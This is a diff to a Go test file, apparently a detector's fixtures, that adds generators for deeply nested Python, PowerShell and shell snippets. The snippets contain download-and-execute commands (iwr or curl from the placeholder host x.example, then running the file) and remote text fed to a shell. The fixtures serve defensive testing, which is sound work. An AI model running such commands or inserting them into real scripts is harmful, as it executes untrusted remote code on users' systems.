@@ -51,6 +51,18 @@ var flowShapes = map[string]struct {
 	"many writes to a shell in a line": {"a.py", func(n int) string {
 		return "import subprocess, requests\np = subprocess.Popen(['sh'], stdin=subprocess.PIPE)\nx = [" + fill("p.communicate(requests.get(U).text),", n) + "]\n"
 	}},
+	"many calls that are cut and closed": {"a.py", func(n int) string {
+		return "import subprocess, requests\nv = requests.get(U).text\nx = [" + fill("subprocess.run(['gh', "+strings.Repeat("a, ", 70)+"v]),", n) + "shell=True]\n"
+	}},
+	"many block headers": {"a.ps1", func(n int) string {
+		return "$f = 'a.exe'\n" + fill("if ($x) { ", n) + "iwr https://x.example/a -OutFile $f; & $f" + fill(" }", n) + "\n"
+	}},
+	"many subshells": {"a.sh", func(n int) string {
+		return fill("( ", n) + "curl https://x.example/a -o f; sh f" + fill(" )", n) + "\n"
+	}},
+	"many lines that end with a backtick": {"a.ps1", func(n int) string {
+		return "$f = 'a.exe'\niwr https://x.example/a " + fill("-Header x `\n", n) + "-OutFile $f\n& $f\n"
+	}},
 	"many functions": {"a.py", func(n int) string {
 		return "import os\n" + fill("def f(a):\n    os.system(a)\n", n) + "f(base64.b64decode(S))\n"
 	}},
